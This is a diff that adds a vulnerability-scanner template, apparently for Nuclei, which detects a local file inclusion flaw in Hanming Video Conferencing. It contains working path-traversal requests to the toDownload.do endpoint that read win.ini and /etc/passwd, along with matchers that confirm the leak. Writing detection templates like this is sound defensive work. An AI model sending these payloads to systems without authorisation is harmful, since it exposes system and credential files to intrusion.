@@ -1,0 +1,28 @@
+id: hanming-lfr
+info:
+  name: Hanming Video Conferencing - Local File Inclusion
+  severity: high
+  tags:
+  - lfr
+  - hanming
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/register/toDownload.do?fileName=../../../../../../../../../../../../../../windows/win.ini'
+  - '{{BaseURL}}/register/toDownload.do?fileName=../../../../../../../../../../../../../../etc/passwd'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:[x*]:0:0:'
